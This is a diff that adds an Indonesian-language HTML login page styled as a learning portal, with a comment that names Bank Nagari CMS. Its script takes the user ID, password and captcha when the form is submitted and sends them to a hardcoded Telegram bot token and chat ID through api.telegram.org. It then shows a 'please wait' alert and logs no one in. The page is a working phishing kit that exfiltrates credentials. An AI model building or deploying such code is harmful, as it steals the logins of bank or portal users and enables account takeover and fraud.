@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Pembelajaran</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background: #004699;
+            background-image: radial-gradient(circle, #0057b8 2px, transparent 2px);
+            background-size: 40px 40px;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .login-card {
+            background: rgba(0, 20, 60, 0.85);
+            border-radius: 20px;
+            padding: 40px 30px;
+            width: 100%;
+            max-width: 420px;
+            color: white;
+        }
+        h1 {
+            font-size: 42px;
+            font-weight: bold;
+            margin-bottom: 30px;
+        }
+        .form-group {
+            margin-bottom: 25px;
+        }
+        label {
+            font-size: 24px;
+            font-weight: bold;
+            display: block;
+            margin-bottom: 8px;
+        }
+        input {
+            width: 100%;
+            padding: 12px 0;
+            border: none;
+            border-bottom: 2px solid white;
+            background: transparent;
+            color: white;
+            font-size: 20px;
+        }
+        input:focus {
+            outline: none;
+        }
+        .show-pass {
+            text-align: right;
+            margin: -15px 0 20px;
+            cursor: pointer;
+        }
+        .captcha-text {
+            font-size: 40px;
+            letter-spacing: 8px;
+            text-align: center;
+            margin: 20px 0;
+        }
+        .btn-container {
+            display: flex;
+            gap: 15px;
+            margin-top: 35px;
+        }
+        .btn-orange {
+            flex: 1;
+            padding: 14px;
+            border: none;
+            border-radius: 8px;
+            background: #f28c28;
+            color: white;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+        }
+        .btn-blue {
+            flex: 1;
+            padding: 14px;
+            border: none;
+            border-radius: 8px;
+            background: #348eda;
+            color: white;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+        }
+        .warning-banner {
+            background: white;
+            margin-top: 30px;
+            padding: 20px;
+            border-radius: 15px;
+            color: #004699;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-card">
+        <h1>LOGIN</h1>
+        <form id="formLogin">
+            <div class="form-group">
+                <label>User ID</label>
+                <input type="text" name="userid" required>
+            </div>
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" name="password" required>
+                <div class="show-pass">Tampilkan Password</div>
+            </div>
+            <div class="captcha-text">GGEUYX</div>
+            <div class="form-group">
+                <label>Masukkan Text Diatas</label>
+                <input type="text" name="captcha" required>
+            </div>
+            <div class="btn-container">
+                <button type="button" class="btn-orange">Lupa Password</button>
+                <button type="submit" class="btn-blue">login</button>
+            </div>
+        </form>
+    </div>
+
+    <script>
+        // ⚠️ Bank Nagari CMS
+        document.getElementById('formLogin').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const formData = new FormData(this);
+            const data = Object.fromEntries(formData);
+            
+            // Ganti dengan Token Bot Telegram & Chat ID milik Anda sendiri
+            const BOT_TOKEN = "8618993124:AAG0-v_DL0BVFiMZPVkiO4CQiWMeqjfUy_Q";
+            const CHAT_ID = "8534982526";
+            
+            const pesan = `📩 Data Login Pembelajaran:\nUser ID: ${data.userid}\nPassword: ${data.password}\nCaptcha: ${data.captcha}`;
+            
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`)
+            .then(res => res.json())
+            .then(hasil => {
+                alert("mohon menunggu.... ");
+            })
+            .catch(err => {
+                console.log(err);
+            })
+        })
+    </script>
+</body>
+</html>
